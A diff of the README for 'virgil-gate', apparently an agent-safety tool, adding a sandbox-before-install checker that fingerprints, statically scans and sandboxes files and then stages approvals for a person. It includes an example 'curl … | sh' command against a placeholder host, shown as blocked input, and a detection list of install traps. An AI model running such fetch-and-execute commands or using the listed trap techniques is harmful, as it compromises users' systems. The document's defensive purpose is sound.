@@ -15,7 +15,9 @@ If all three pass, it returns a **staged plan** with `requires_human_ack: true`.
 **Try it in 3 seconds:** `python3 demo.py` runs all 8 fixture cases offline and shows what is staged, held as a gap, or refused.
 
 Part of **keymaker**, a small portfolio of checkable agent-safety tools (see the RandoBrandopocalypse profile README).
-Current version: **v1.1.0** (see [CHANGELOG.md](CHANGELOG.md)). Formerly named `action-gate` (renamed before its first release; see [CHANGELOG.md](CHANGELOG.md)).
+Current version: **v1.2.0** (see [CHANGELOG.md](CHANGELOG.md)). Formerly named `action-gate` (renamed before its first release; see [CHANGELOG.md](CHANGELOG.md)).
+
+There is a second command, `install`, for a different moment: someone is about to install or download something. virgil-gate fingerprints that file, looks for obvious traps, and can run a **copy** inside a sandbox. If the sandbox is happy it **stages an approval** for a person. It still does not install anything. See [Sandbox before install](#sandbox-before-install).
 
 It replaces the archived `brokerage-tax-desk` prototype. It does no tax math and knows nothing about any broker.
 
@@ -99,13 +101,70 @@ export VIRGIL_GATE_SOURCE_CHECK_SCRIPTS=/path/to/source-check/scripts
 
 The adapter (`virgil_gate/contract_adapter.py`) only accepts an upstream `validate_contract(data, agent_tools, *, key, now)`. The old v1.0.0 validator (no signature, hidden clock) is refused with `VALIDATOR_NOT_HARDENED`. Upstream error codes are mapped to the gate's codes and the original is kept in `upstream_code`.
 
+## Sandbox before install
+
+An agent, or a person in a hurry, can install something that runs immediately: a `curl … | sh` one-liner, a copied script, a Python file, or a folder of agent instructions (a "skill folder"). virgil-gate's install checker stands in front of that. It does not install. It answers **blocked** or **staged**.
+
+Blocked means do not install. Staged means a person may read the result and, if they agree, install **the same file** themselves.
+
+### Try it
+
+Use the same published test key as the examples above. It is not a secret. Use a different key for anything real.
+
+```bash
+export VIRGIL_GATE_HMAC_KEY='TEST-ONLY-DUMMY-KEY-not-a-secret-virgil-gate-fixtures'
+
+# A curl-pipe-to-shell command. Blocked. Nothing is downloaded and nothing is run.
+python3 -m virgil_gate install check \
+  --command 'curl https://example.invalid/setup.sh | sh'
+
+# A notes-only folder is not an approval. Nothing ran, so the exit code is not 0.
+python3 -m virgil_gate install check \
+  --artifact examples/samples/docs_only_skill
+```
+
+`examples/pre-install-hook.py` is the same check, written so a person can put it in front of an install. The hook never installs.
+
+An approval is staged only when the Docker runner's host-side network log shows no attempt, the sample exits 0, and the host scan of the work directory is clean. `verify` accepts that receipt only when `sandbox.host_attested` is true. A plugin you opt into can still stage a result, and `verify` rejects it unless that flag is set, which the plugin path does not set. A folder of notes is `INERT_REVIEW` and does not exit 0. `install verify` uses the current time and requires the human ack unless you pass `--no-require-ack`. `--as-of` on `check` must be within five minutes of now. `verify` does not accept `--as-of`. `verify --emit DIR` copies the exact approved bytes into an empty folder, using the recorded mode bits, and does not follow symlinks. It still does not install them.
+
+### What it does, in order
+
+1. **Copies the file** into a private folder and fingerprints it with sha256. For a folder, the fingerprint covers every file (a skill folder). A symlink or a hard link is refused, so the checker cannot be pointed at a different file than the one it hashed.
+2. **Reads the copy** for obvious traps before running anything: `curl | sh`, base64 piped into a shell, `exec` of a decoded payload, startup-file edits (shell rc, cron, launchd), privilege escalation, secret files, npm install scripts.
+3. **Runs a copy only inside a sandbox**, and only if the static check did not already block. There is no host audit runner. Untrusted code is not executed on this machine.
+   - `docker` (the default) — the sample container keeps the previous limits (not root, capabilities dropped, default seccomp, `--pull=never`, `--ipc=none`, a read-only root, a host-mounted `/work`). Its network namespace is the sinkhole container: `--network=none`, `--cap-drop=ALL`, `--cap-add=NET_ADMIN`, dummy route, and TCP/UDP redirected to a local listener. Both images are pinned with `@sha256:…`. The host reads `docker logs`. When IPv6 is on, `dummy0` is set to `addrgenmode none` before it comes up, so a quiet sample does not emit a router solicitation. That command is skipped when IPv6 is off, because it would abort setup. A pass requires the ready nonce, zero attempts, IPv6 on and counted, exit 0, an unchanged original, and a clean host scan. The receipt records `sandbox.ipv6` as `on`, `disabled`, or `unobservable`. A missing value is recorded as `unobservable`. Disabled, unreadable, or missing IPv6 is not a pass, and `verify` rejects it. That is evidence of no network attempt during the run, not evidence that the file is safe. Shell scripts are not run.
+   - `plugin` — a program you supply. It does not run unless you pass `--trust-external-sandbox`. It is a process on this machine. The HMAC key is not in its environment and is not read into the checker until that process has exited. You are still trusting the program you named. `verify` does not treat its receipt as attested.
+4. **Signs a receipt** after every child has exited. On Linux and macOS the process re-execs at startup so the key is not in `/proc/<pid>/environ` or `ps eww`. Pass `--key-file` or `--key-fd` so the key does not have to sit in the shell that started the checker. When either flag is present it is the only key: an empty file or fd is an error and does not fall back to the environment. The shell can still have the key if you exported it; that process is an ancestor this tool does not control. Windows does not re-exec, because a pipe does not survive that, and the sample is not run on the host there. The MAC is HMAC-SHA256 over a domain-separated prefix plus the canonical JSON. The key must be at least 16 bytes.
+5. **Stages** only for an attested Docker run, or for a plugin you explicitly trusted. You get `requires_human_ack: true`, `installed: false`, `executed: false`. Notes are not staged.
+
+Any of these is **blocked**: no report, a bad report, a network attempt (including IPv6 and a packet that is not TCP or UDP — those hit a drop counter), a startup file such as `.bashrc` created in the work directory, the file's sha256 does not match, the sandbox times out, the copy changes during the check, more than one Python file, `setup.py` / `conftest.py` / `*.pth`, `exec` next to a network import, agent config (`.mcp.json`, `.claude/`, `.cursor/`, `.vscode/`, `.devcontainer/`), package config (`package.json`, `pyproject.toml`, `requirements*.txt`, `constraints*.txt`), or a shell command in `SKILL.md`, a fenced block, an inline code span, or an indented code block. Indented code follows CommonMark tab stops, so one to three spaces and a tab count, and a zero-width character in front of the indent is stripped first. Prose that is not in one of those blocks is not fully covered.
+
+The published sinkhole image is `nicolaka/netshoot` pinned by digest. `docker/sinkhole.Dockerfile` is a smaller image (Python, iptables, ip6tables, iproute2) that CI builds and passes as `--sinkhole-image`.
+
+A zip or wheel is read for booby-trapped paths and obvious traps. The built-in runners do not execute it.
+
+A sample can tell it is in the checker: `HOME` is the throwaway folder, bytecode writing is off, and the usual secret env vars are absent. That does not turn a quiet sample into an approval.
+
+### Exit codes for install
+
+| Exit | Status | Meaning |
+|---|---|---|
+| 0 | `STAGED` | Approval is waiting for a person. Nothing was installed. |
+| 3 | `BLOCKED` | Do not install. |
+| 4 | `INPUT_ERROR` | Bad arguments or unreadable file. One line of JSON. |
+
+`install verify` requires the ack and a container approval unless you opt out with `--no-require-ack` or `--no-require-container`. The Python checker does not produce an approval to verify.
+
 ## What this does NOT do
 
-- **It does not execute anything.** No payments, orders, emails, posts or API calls. It only produces a plan.
+- **It does not install, download, or run your install command.** `curl | sh` is classified and refused. It is not fetched.
+- **`stage` does not execute the plan.** No payments, orders, emails, posts, or API calls. It only produces a plan.
+- **A sandbox run is not an install.** The container may run a copy. The file you named is not installed, and the checker will not run the install for you.
+- **A clean Docker pass means no network attempt was logged during the run.** A sample that can tell it is being checked can stay quiet and still be hostile.
 - **It does not verify facts itself.** It trusts that `verified: true` dependencies were checked by someone or something else; it only refuses when they weren't.
 - **It does not give financial, tax, or legal advice**, and does no tax or pricing math.
 - **It does not protect against someone who holds the HMAC key.** The signature stops edits by anyone (or any web page, file, or agent) without the key.
-- **It does not record the human's acknowledgment.** That happens outside this tool, against `plan_sha256`.
+- **`stage` does not record the human's acknowledgment.** That happens outside this tool, against `plan_sha256`. `install verify` checks an ack you pass in. It still does not install.
 - **It is not production-hardened or audited.** It's a small reference design with tests.
 
 ## Layout
@@ -113,13 +172,22 @@ The adapter (`virgil_gate/contract_adapter.py`) only accepts an upstream `valida
 ```text
 virgil_gate/
   cli.py                 # argparse CLI, exit codes
-  gate.py                # the decision order above
+  gate.py                # contract decision order (stage)
+  install_gate.py        # sandbox-before-install decision order
+  install_pin.py         # sha256 pin, symlink and hard-link refusal
+  install_static.py      # checks that run before detonation
+  install_sandbox.py     # docker and plugin runners
+  install_receipt.py     # HMAC receipt sign and verify
+  sinkhole.py            # network log that runs inside the sinkhole container
+  audit_worker.py        # child process used inside the sample container
   contract_adapter.py    # the only place contract_validate is called
   reference_validator.py # bundled hardened contract_validate (stdlib only)
   canonical.py           # strict JSON loading, timestamps
   fixtures.py            # contractor-quote fixture builder + TEST-ONLY dummy key
   schemas/source-check.handoff.v1.schema.json
 fixtures/contractor-quote/  # generated fixtures
+examples/samples/           # harmless and obviously-bad install fixtures
+examples/pre-install-hook.py
 scripts/                    # make_fixtures.py, make_sample_contract.py
 tests/                      # unittest; no network
 ```
